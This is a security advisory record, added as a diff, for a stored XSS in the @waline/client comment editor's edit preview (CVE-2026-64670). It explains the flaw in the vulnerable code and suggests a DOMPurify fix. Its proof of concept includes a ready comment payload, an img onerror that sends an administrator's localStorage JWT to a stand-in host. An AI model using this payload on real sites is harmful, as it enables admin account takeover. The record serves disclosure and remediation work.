@@ -1,0 +1,312 @@
+advisory_id: GHSA-crj3-q72p-ggqm
+datasource_id: github_osv/GHSA-crj3-q72p-ggqm
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-crj3-q72p-ggqm/GHSA-crj3-q72p-ggqm.json
+aliases:
+  - CVE-2026-64670
+summary: |
+  @waline/client vulnerable to stored XSS through unsanitized comment edit previews
+  ### Summary
+
+  `@waline/client` renders the comment editor's live preview with `marked` and no sanitizer (`utils/markdown.ts`), and the preview is injected with `v-html`.
+
+  When a comment is edited, the editor is seeded with the comment's raw, un-sanitized body (`orig`).
+
+  Only administrators and the comment owner can edit. So an administrator who clicks Edit on an attacker's comment renders that attacker's raw HTML in their own session: an unauthenticated commenter achieves privilege-escalation stored XSS against a moderator with a single Edit click.
+
+  ### Details
+
+  `packages/client/src/utils/markdown.ts:18-37` renders markdown with `marked` and returns the raw HTML with no sanitization (the client bundles no DOMPurify):
+
+  ```ts
+  return marked.parse(parseEmoji(content, emojiMap)) as string;
+  ```
+
+  `packages/client/src/components/CommentBox.vue`:
+
+  ```ts
+  onMounted(() => {
+    if (props.edit?.objectId) editor.value = props.edit.orig; // :509  raw comment body
+    watchImmediate(() => editor.value, (value) => {
+      previewText.value = parseMarkdown(value, { ... });        // :519  runs immediately on mount
+    });
+  });
+  ```
+
+  ```html
+  <div v-show="showPreview" class="wl-preview">     <!-- :616  v-show keeps the node in the DOM -->
+    <div class="wl-content" v-html="previewText" /> <!-- :621 -->
+  </div>
+  ```
+
+  `watchImmediate` runs the callback synchronously at mount, so `previewText` is populated with the unsanitized render as soon as the box mounts in edit mode.
+
+  `v-show` (not `v-if`) means the `v-html` node is present in the DOM (display:none), so an `<img onerror>` fires without the moderator ever opening the preview tab.
+
+  The tainted value is the attacker's raw comment. `packages/server/src/controller/comment.js:41` sets `comment.orig = comment.comment` for any logged-in user before `:55` runs DOMPurify, so `orig` is the pre-sanitization body. `formatCmt` returns it to logged-in users, and `CommentCard.vue:104` shows the Edit button to admin or owner.
+
+  ### Proof of concept
+
+  1. As an anonymous user, post a comment whose body is the payload below via `POST /api/comment`:
+
+  ```
+  POST /api/comment
+  { "url": "/any-post", "nick": "a", "comment": "<img src=x onerror=fetch('//evil.example/'+JSON.parse(localStorage.WALINE_USER).token)>" }
+  ```
+
+  2. On the public page the server sanitizes the display copy (markdown-it -> DOMPurify), so nothing fires for ordinary readers and the comment shows as a broken image. The raw body is stored in `orig`.
+
+  3. As an administrator or the comment owner, click Edit on that comment during normal moderation.
+
+  4. `CommentBox` mounts, seeds the editor with the raw `orig`, and `watchImmediate` immediately renders it through `parseMarkdown` (marked, no sanitizer) into the `v-html` preview node. Because the preview uses `v-show` (display:none), that node is already in the DOM without opening the preview tab, so `onerror` fires at once in the admin's session and exfiltrates their `localStorage` JWT.
+
+  The server's own comment guard strips this same `<img onerror>` on the stored display copy, which is why the public listing is safe; the edit preview is the unguarded path.
+
+  ### Impact
+
+  The waline JWT is in same-origin `localStorage`, so the payload can read it, yielding full administrative account takeover.
+
+  ### Suggested fix
+
+  Sanitize `parseMarkdown`'s output with DOMPurify before returning it, mirroring the server guard: add `dompurify` to `@waline/client` and wrap the return in `DOMPurify.sanitize(..., { FORBID_TAGS: ['form','input','style'], FORBID_ATTR: ['autoplay','style'] })`.
+impacted_packages:
+  - purl: pkg:npm/%40waline/client
+    affected_versions: vers:npm/<=3.16.2
+    fixed_versions:
+    affected_packages:
+      - pkg:npm/%40waline/client@0.1.2
+      - pkg:npm/%40waline/client@0.2.0
+      - pkg:npm/%40waline/client@0.3.1
+      - pkg:npm/%40waline/client@0.4.1
+      - pkg:npm/%40waline/client@0.4.2
+      - pkg:npm/%40waline/client@0.4.3
+      - pkg:npm/%40waline/client@0.5.0
+      - pkg:npm/%40waline/client@0.5.1
+      - pkg:npm/%40waline/client@0.5.2
+      - pkg:npm/%40waline/client@0.5.3
+      - pkg:npm/%40waline/client@0.6.0
+      - pkg:npm/%40waline/client@0.7.0
+      - pkg:npm/%40waline/client@0.8.1
+      - pkg:npm/%40waline/client@0.8.2
+      - pkg:npm/%40waline/client@0.8.3
+      - pkg:npm/%40waline/client@0.8.5
+      - pkg:npm/%40waline/client@0.8.6
+      - pkg:npm/%40waline/client@0.9.0
+      - pkg:npm/%40waline/client@0.10.0
+      - pkg:npm/%40waline/client@0.10.1
+      - pkg:npm/%40waline/client@0.10.2
+      - pkg:npm/%40waline/client@0.11.0
+      - pkg:npm/%40waline/client@0.12.0
+      - pkg:npm/%40waline/client@0.12.1
+      - pkg:npm/%40waline/client@0.12.2
+      - pkg:npm/%40waline/client@0.13.0
+      - pkg:npm/%40waline/client@0.14.0
+      - pkg:npm/%40waline/client@0.14.1
+      - pkg:npm/%40waline/client@0.14.2
+      - pkg:npm/%40waline/client@0.14.3
+      - pkg:npm/%40waline/client@0.14.4
+      - pkg:npm/%40waline/client@0.14.5
+      - pkg:npm/%40waline/client@0.14.6
+      - pkg:npm/%40waline/client@0.14.7
+      - pkg:npm/%40waline/client@0.14.8
+      - pkg:npm/%40waline/client@0.15.0
+      - pkg:npm/%40waline/client@0.16.0
+      - pkg:npm/%40waline/client@0.16.1
+      - pkg:npm/%40waline/client@0.16.2
+      - pkg:npm/%40waline/client@0.17.0
+      - pkg:npm/%40waline/client@1.0.0-beta.0
+      - pkg:npm/%40waline/client@1.0.0-beta.1
+      - pkg:npm/%40waline/client@1.0.0-beta.2
+      - pkg:npm/%40waline/client@1.0.0-beta.3
+      - pkg:npm/%40waline/client@1.0.0-beta.4
+      - pkg:npm/%40waline/client@1.0.0-beta.5
+      - pkg:npm/%40waline/client@1.0.0
+      - pkg:npm/%40waline/client@1.0.1
+      - pkg:npm/%40waline/client@1.0.2
+      - pkg:npm/%40waline/client@1.1.0
+      - pkg:npm/%40waline/client@1.1.1
+      - pkg:npm/%40waline/client@1.1.2
+      - pkg:npm/%40waline/client@1.1.3
+      - pkg:npm/%40waline/client@1.2.0
+      - pkg:npm/%40waline/client@1.2.1
+      - pkg:npm/%40waline/client@1.2.2
+      - pkg:npm/%40waline/client@1.2.3
+      - pkg:npm/%40waline/client@1.2.4
+      - pkg:npm/%40waline/client@1.3.0
+      - pkg:npm/%40waline/client@1.3.1
+      - pkg:npm/%40waline/client@1.3.2
+      - pkg:npm/%40waline/client@1.3.3
+      - pkg:npm/%40waline/client@1.3.4
+      - pkg:npm/%40waline/client@1.3.5
+      - pkg:npm/%40waline/client@1.3.6
+      - pkg:npm/%40waline/client@1.3.7
+      - pkg:npm/%40waline/client@1.3.8
+      - pkg:npm/%40waline/client@1.3.9
+      - pkg:npm/%40waline/client@1.3.10
+      - pkg:npm/%40waline/client@1.3.11
+      - pkg:npm/%40waline/client@1.4.0
+      - pkg:npm/%40waline/client@1.5.0
+      - pkg:npm/%40waline/client@1.5.1
+      - pkg:npm/%40waline/client@1.5.2
+      - pkg:npm/%40waline/client@1.5.3
+      - pkg:npm/%40waline/client@1.5.4
+      - pkg:npm/%40waline/client@1.6.0
+      - pkg:npm/%40waline/client@2.0.0-alpha.0
+      - pkg:npm/%40waline/client@2.0.0-alpha.1
+      - pkg:npm/%40waline/client@2.0.0-alpha.2
+      - pkg:npm/%40waline/client@2.0.0-alpha.3
+      - pkg:npm/%40waline/client@2.0.0-alpha.4
+      - pkg:npm/%40waline/client@2.0.0
+      - pkg:npm/%40waline/client@2.0.1
+      - pkg:npm/%40waline/client@2.0.2
+      - pkg:npm/%40waline/client@2.0.3
+      - pkg:npm/%40waline/client@2.0.4
+      - pkg:npm/%40waline/client@2.0.5
+      - pkg:npm/%40waline/client@2.0.6
+      - pkg:npm/%40waline/client@2.0.7
+      - pkg:npm/%40waline/client@2.1.0
+      - pkg:npm/%40waline/client@2.1.1
+      - pkg:npm/%40waline/client@2.1.2-test.0
+      - pkg:npm/%40waline/client@2.1.2
+      - pkg:npm/%40waline/client@2.2.0
+      - pkg:npm/%40waline/client@2.3.0
+      - pkg:npm/%40waline/client@2.3.1
+      - pkg:npm/%40waline/client@2.3.2
+      - pkg:npm/%40waline/client@2.4.0
+      - pkg:npm/%40waline/client@2.4.1
+      - pkg:npm/%40waline/client@2.4.2
+      - pkg:npm/%40waline/client@2.5.0
+      - pkg:npm/%40waline/client@2.5.1
+      - pkg:npm/%40waline/client@2.6.0
+      - pkg:npm/%40waline/client@2.6.1
+      - pkg:npm/%40waline/client@2.6.2
+      - pkg:npm/%40waline/client@2.6.3
+      - pkg:npm/%40waline/client@2.6.4
+      - pkg:npm/%40waline/client@2.7.0
+      - pkg:npm/%40waline/client@2.7.1
+      - pkg:npm/%40waline/client@2.8.0
+      - pkg:npm/%40waline/client@2.8.1
+      - pkg:npm/%40waline/client@2.9.0
+      - pkg:npm/%40waline/client@2.9.1
+      - pkg:npm/%40waline/client@2.10.0
+      - pkg:npm/%40waline/client@2.11.0
+      - pkg:npm/%40waline/client@2.11.1
+      - pkg:npm/%40waline/client@2.11.2
+      - pkg:npm/%40waline/client@2.11.3
+      - pkg:npm/%40waline/client@2.12.0
+      - pkg:npm/%40waline/client@2.13.0
+      - pkg:npm/%40waline/client@2.13.1
+      - pkg:npm/%40waline/client@2.14.0
+      - pkg:npm/%40waline/client@2.14.1
+      - pkg:npm/%40waline/client@2.14.2
+      - pkg:npm/%40waline/client@2.14.3
+      - pkg:npm/%40waline/client@2.14.4
+      - pkg:npm/%40waline/client@2.14.5
+      - pkg:npm/%40waline/client@2.14.6
+      - pkg:npm/%40waline/client@2.14.7
+      - pkg:npm/%40waline/client@2.14.8
+      - pkg:npm/%40waline/client@2.14.9
+      - pkg:npm/%40waline/client@2.15.0
+      - pkg:npm/%40waline/client@2.15.1
+      - pkg:npm/%40waline/client@2.15.2
+      - pkg:npm/%40waline/client@2.15.3
+      - pkg:npm/%40waline/client@2.15.4
+      - pkg:npm/%40waline/client@2.15.5-alpha.0
+      - pkg:npm/%40waline/client@2.15.5
+      - pkg:npm/%40waline/client@2.15.6
+      - pkg:npm/%40waline/client@2.15.7
+      - pkg:npm/%40waline/client@2.15.8
+      - pkg:npm/%40waline/client@3.0.0-alpha.1
+      - pkg:npm/%40waline/client@3.0.0-alpha.2
+      - pkg:npm/%40waline/client@3.0.0-alpha.3
+      - pkg:npm/%40waline/client@3.0.0-alpha.4
+      - pkg:npm/%40waline/client@3.0.0-alpha.5
+      - pkg:npm/%40waline/client@3.0.0-alpha.6
+      - pkg:npm/%40waline/client@3.0.0-alpha.7
+      - pkg:npm/%40waline/client@3.0.0-alpha.8
+      - pkg:npm/%40waline/client@3.0.0-alpha.9
+      - pkg:npm/%40waline/client@3.0.0-alpha.10
+      - pkg:npm/%40waline/client@3.0.0-alpha.11
+      - pkg:npm/%40waline/client@3.0.0-alpha.12
+      - pkg:npm/%40waline/client@3.0.0
+      - pkg:npm/%40waline/client@3.0.1
+      - pkg:npm/%40waline/client@3.1.0
+      - pkg:npm/%40waline/client@3.1.1
+      - pkg:npm/%40waline/client@3.1.2
+      - pkg:npm/%40waline/client@3.1.3
+      - pkg:npm/%40waline/client@3.2.0
+      - pkg:npm/%40waline/client@3.2.1
+      - pkg:npm/%40waline/client@3.2.2
+      - pkg:npm/%40waline/client@3.2.3
+      - pkg:npm/%40waline/client@3.2.4
+      - pkg:npm/%40waline/client@3.2.5
+      - pkg:npm/%40waline/client@3.2.6
+      - pkg:npm/%40waline/client@3.2.7
+      - pkg:npm/%40waline/client@3.3.0
+      - pkg:npm/%40waline/client@3.3.1
+      - pkg:npm/%40waline/client@3.3.2
+      - pkg:npm/%40waline/client@3.4.0
+      - pkg:npm/%40waline/client@3.4.1
+      - pkg:npm/%40waline/client@3.4.2
+      - pkg:npm/%40waline/client@3.4.3
+      - pkg:npm/%40waline/client@3.5.0
+      - pkg:npm/%40waline/client@3.5.1
+      - pkg:npm/%40waline/client@3.5.2
+      - pkg:npm/%40waline/client@3.5.3
+      - pkg:npm/%40waline/client@3.5.4
+      - pkg:npm/%40waline/client@3.5.5
+      - pkg:npm/%40waline/client@3.5.6
+      - pkg:npm/%40waline/client@3.5.7
+      - pkg:npm/%40waline/client@3.6.0
+      - pkg:npm/%40waline/client@3.7.0
+      - pkg:npm/%40waline/client@3.7.1
+      - pkg:npm/%40waline/client@3.8.0
+      - pkg:npm/%40waline/client@3.9.0
+      - pkg:npm/%40waline/client@3.10.0
+      - pkg:npm/%40waline/client@3.11.0
+      - pkg:npm/%40waline/client@3.12.0
+      - pkg:npm/%40waline/client@3.12.1
+      - pkg:npm/%40waline/client@3.12.2
+      - pkg:npm/%40waline/client@3.13.0
+      - pkg:npm/%40waline/client@3.14.0
+      - pkg:npm/%40waline/client@3.15.0
+      - pkg:npm/%40waline/client@3.15.1
+      - pkg:npm/%40waline/client@3.15.2
+      - pkg:npm/%40waline/client@3.16.0
+      - pkg:npm/%40waline/client@3.16.1
+      - pkg:npm/%40waline/client@3.16.2
+    fixed_packages: []
+    fixed_in_commits: []
+    introduced_in_commits: []
+severities:
+  - score: '9.3'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-crj3-q72p-ggqm/GHSA-crj3-q72p-ggqm.json
+  - score: CRITICAL
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-116
+  - CWE-79
+references:
+  - url: https://github.com/walinejs/waline
+    reference_type:
+    reference_id:
+  - url: https://github.com/walinejs/waline/security/advisories/GHSA-crj3-q72p-ggqm
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-64670
+    reference_type:
+    reference_id: CVE-2026-64670
+exploits: []
+status: Published
+date_published: '2026-11-25 15:26:23+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '8.4'
+  risk_score: '4.2'
